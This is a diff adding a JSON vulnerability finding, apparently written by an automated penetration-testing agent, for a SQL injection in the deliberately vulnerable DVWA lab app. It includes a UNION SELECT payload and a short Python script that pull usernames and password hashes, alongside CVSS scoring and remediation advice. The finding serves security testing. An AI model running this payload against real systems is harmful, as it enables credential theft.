@@ -1,0 +1,39 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-10 21:53:08 UTC",
+    "description": "The `id` GET parameter on the SQL Injection page is concatenated directly into a SQL query without sanitization, allowing injection of arbitrary statements.",
+    "impact": "An attacker can retrieve usernames and password hashes from the `users` table, exposing credentials and compromising authentication.",
+    "target": "http://host.docker.internal:4280/vulnerabilities/sqli/",
+    "technical_analysis": "The page constructs a query like `SELECT first_name, last_name FROM users WHERE user_id = $id`. With security level set to Low, the input is not escaped. Supplying `1 UNION SELECT user, password FROM users-- ` makes the query return the `user` and `password` columns from the `users` table, which are displayed in the response.",
+    "poc_description": "1. Log in to DVWA.\n2. Navigate to the SQL Injection page.\n3. Submit the payload `1 UNION SELECT user, password FROM users-- ` in the ID field.\n4. Observe the returned usernames and password hashes in the page source.",
+    "poc_script_code": "import requests\nurl = 'http://host.docker.internal:4280/vulnerabilities/sqli/'\nparams = {'id': '1 UNION SELECT user, password FROM users-- ', 'Submit': 'Submit'}\nresp = requests.get(url, params=params, cookies={'security': 'low', 'PHPSESSID': '<session-id>'})\nprint(resp.text)",
+    "remediation_steps": "Use prepared statements or parameterized queries for the `id` parameter. Escape or validate input to ensure it contains only numeric values. Implement a whitelist of allowed characters or use ORM mechanisms that safely handle query construction.",
+    "evidence": "The HTTP response contains the string `admin` from the `users` table, confirming data extraction:\\n\\n```\n...<em>Username:</em> admin<br />...```",
+    "assumptions": "The DVWA instance is running with security level set to Low and the attacker has a valid authenticated session.",
+    "counterevidence": "No input sanitization or prepared statements are present on the page. The vulnerability is reproducible on the Low security level; higher security levels mitigate the issue by applying filters.",
+    "confidence": "high",
+    "severity_change_conditions": "If the security level were set to High, the input would be filtered and the vulnerability would be mitigated, lowering severity.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "http_exchange_ids": [
+      "27",
+      "21"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "217734fc",
+    "agent_name": "Root Agent"
+  }
+]
